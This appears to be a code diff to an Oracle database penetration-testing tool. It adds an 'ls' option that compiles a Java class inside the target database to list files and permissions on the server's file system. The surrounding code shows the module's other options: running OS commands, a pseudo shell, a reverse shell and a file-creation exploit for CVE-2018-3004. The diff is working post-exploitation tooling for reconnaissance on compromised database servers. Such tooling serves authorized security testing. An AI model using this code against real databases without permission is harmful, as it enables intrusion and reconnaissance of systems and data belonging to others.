@@ -83,6 +83,45 @@ CREATE OR REPLACE AND COMPILE JAVA SOURCE NAMED "OSCommand" AS
 		self.SOURCE_DROP_CLASS = "DROP JAVA SOURCE \"OSCommand\""
 		self.SOURCE_DROP_OS_COMMAND_RAW = "DROP FUNCTION oscmd_raw"
 		self.SOURCE_DROP_OS_COMMAND = "DROP FUNCTION oscmd"
+		# List a directory with java.io.File (runs inside the JVM; no OS command / no child process,
+		self.SOURCE_LIST_DIR_CLASS = r"""
+CREATE OR REPLACE AND COMPILE JAVA SOURCE NAMED "OSListDir" AS
+  import java.io.*;
+  public class OSListDir {
+	public static String list(String path) {
+	  final StringBuffer sb = new StringBuffer();
+	  try {
+		File dir = new File(path);
+		File[] files = dir.listFiles();
+		if (files == null) {
+		  sb.append("Cannot list (not a directory, does not exist, or not permitted): " + path + "\n");
+		} else {
+		  // Probe each attribute independently: a SecurityException on one entry (e.g. no write
+		  // permission for a low-privileged user) must not abort the whole listing. The name
+		  // needs no permission, so every entry is always reported; unknown attributes show "?".
+		  for (int i = 0; i < files.length; i++) {
+			File f = files[i];
+			String type = "?", r = "?", w = "?";
+			long len = -1;
+			try { type = f.isDirectory() ? "d" : "-"; } catch (Exception e) {}
+			try { r = f.canRead() ? "r" : "-"; } catch (Exception e) {}
+			try { w = f.canWrite() ? "w" : "-"; } catch (Exception e) {}
+			try { len = f.length(); } catch (Exception e) {}
+			sb.append(type + r + w + "\t" + len + "\t" + f.getName() + "\n");
+		  }
+		}
+	  } catch (Exception ex) {
+		sb.append("Exception: " + ex.getMessage());
+	  }
+	  return sb.toString();
+	}
+  }"""
+		self.SOURCE_LIST_DIR_RAW_CREATE_FUNCTION = "CREATE OR REPLACE FUNCTION oslsdir_raw (p_path IN VARCHAR2) RETURN VARCHAR2 AS LANGUAGE JAVA NAME 'OSListDir.list (java.lang.String) return java.lang.String';"
+		self.SOURCE_LIST_DIR_CREATE_FUNCTION = "CREATE OR REPLACE FUNCTION oslsdir (p_path IN VARCHAR2) RETURN CLOB AS BEGIN RETURN TO_CLOB(oslsdir_raw(p_path)); END;"
+		self.SOURCE_LIST_DIR_EXEC = "select oslsdir('{0}') from dual"
+		self.SOURCE_DROP_LIST_DIR_CLASS = "DROP JAVA SOURCE \"OSListDir\""
+		self.SOURCE_DROP_LIST_DIR_RAW = "DROP FUNCTION oslsdir_raw"
+		self.SOURCE_DROP_LIST_DIR = "DROP FUNCTION oslsdir"
 		self.LINUX_CMD_ERROR = 'No such file or directory'
 		self.JAVA_SESSION_CLEARED = "Java session state cleared"
 		
@@ -141,6 +180,70 @@ CREATE OR REPLACE AND COMPILE JAVA SOURCE NAMED "OSCommand" AS
 			logging.warning("Impossible to drop the class: {0}".format(self.cleanError(status)))
 			return status
 		return True
+
+	def createClassAndFunctionToListDir(self):
+		'''
+		CREATE AND COMPILE the OSListDir JAVA CLASS and the functions to call it
+		'''
+		logging.info("Create and compile the java class to list directories")
+		status = self.__execPLSQL__(self.SOURCE_LIST_DIR_CLASS)
+		if isinstance(status,Exception):
+			logging.info("Impossible to create and compile the java class: {0}".format(self.cleanError(status)))
+			return status
+		status = self.__execPLSQL__(self.SOURCE_LIST_DIR_RAW_CREATE_FUNCTION)
+		if isinstance(status,Exception):
+			logging.info("Impossible to create function to call java: {0}".format(self.cleanError(status)))
+			return status
+		status = self.__execPLSQL__(self.SOURCE_LIST_DIR_CREATE_FUNCTION)
+		if isinstance(status,Exception):
+			logging.info("Impossible to create function to call java: {0}".format(self.cleanError(status)))
+			return status
+		return True
+
+	def deleteClassAndFunctionToListDir(self):
+		'''
+		Delete the OSListDir JAVA CLASS and the created functions
+		'''
+		logging.info("Delete the PL/SQL functions and java class created for listing")
+		status = self.__execPLSQL__(self.SOURCE_DROP_LIST_DIR_RAW)
+		if isinstance(status,Exception):
+			logging.warning("Impossible to drop the function: {0}".format(self.cleanError(status)))
+		status = self.__execPLSQL__(self.SOURCE_DROP_LIST_DIR)
+		if isinstance(status,Exception):
+			logging.warning("Impossible to drop the function: {0}".format(self.cleanError(status)))
+		status = self.__execPLSQL__(self.SOURCE_DROP_LIST_DIR_CLASS)
+		if isinstance(status,Exception):
+			logging.warning("Impossible to drop the class: {0}".format(self.cleanError(status)))
+			return status
+		return True
+
+	def listDirectory(self, path, printResponse=True):
+		'''
+		List files/folders in a remote directory using java.io.File.
+		No OS command is executed (works on Windows and Linux).
+		Returns the listing string, '' when empty/not listable, or an Exception.
+		'''
+		status = self.createClassAndFunctionToListDir()
+		if status != True:
+			self.args['print'].badNews("Impossible to use the JAVA library to list a directory: {0}".format(str(status)))
+			return status
+		escapedPath = path.replace("'", "''")
+		logging.info("List the remote directory: {0}".format(path))
+		data = self.__execQuery__(query=self.SOURCE_LIST_DIR_EXEC.format(escapedPath),ld=[])
+		result = None
+		if isinstance(data,Exception):
+			logging.info("Impossible to list the directory: {0}".format(str(data)))
+			self.args['print'].badNews("Impossible to list the directory `{0}`: {1}".format(path, self.cleanError(data)))
+			result = data
+		elif data[0][0] == None:
+			self.args['print'].unknownNews("No entries returned for `{0}` (empty, not a directory, or not permitted)".format(path))
+			result = ''
+		else:
+			result = data[0][0].read()
+			if printResponse == True:
+				self.args['print'].printOSCmdOutput(result)
+		self.deleteClassAndFunctionToListDir()
+		return result
 
 	def __runOSCmd__ (self, cmd, printResponse=True, retryNb=1):
 		'''
@@ -348,7 +451,7 @@ def runjavaModule(args):
 	Run the JAVA module
 	'''
 	status = True
-	if checkOptionsGivenByTheUser(args,["test-module", "shell", "reverse-shell", "exec", "create-file-CVE-2018-3004"]) == False : return EXIT_MISS_ARGUMENT
+	if checkOptionsGivenByTheUser(args,["test-module", "shell", "reverse-shell", "exec", "ls", "create-file-CVE-2018-3004"]) == False : return EXIT_MISS_ARGUMENT
 	java = Java(args)
 	status = java.connection(stopIfError=True)
 	if args['test-module'] == True :
@@ -361,6 +464,10 @@ def runjavaModule(args):
 	if args['exec'] != None:
 		args['print'].title("Execute the `{0}` on the {1} server".format(args['exec'],args['server']))
 		status = java.execOSCommand(cmd=args['exec'],printResponse=True, needCreateClassAndFunction = True, needDeleteClassAndFunction = True)
+	#Option 1b: list a directory with java.io.File (no OS command executed)
+	if args['ls'] != None:
+		args['print'].title("List the directory `{0}` on the {1} server (java.io.File)".format(args['ls'],args['server']))
+		status = java.listDirectory(path=args['ls'], printResponse=True)
 	#Option 2: shell
 	if args['shell'] == True:
 		args['print'].title("Try to give you a pseudo shell to the {0} server".format(args['server']))
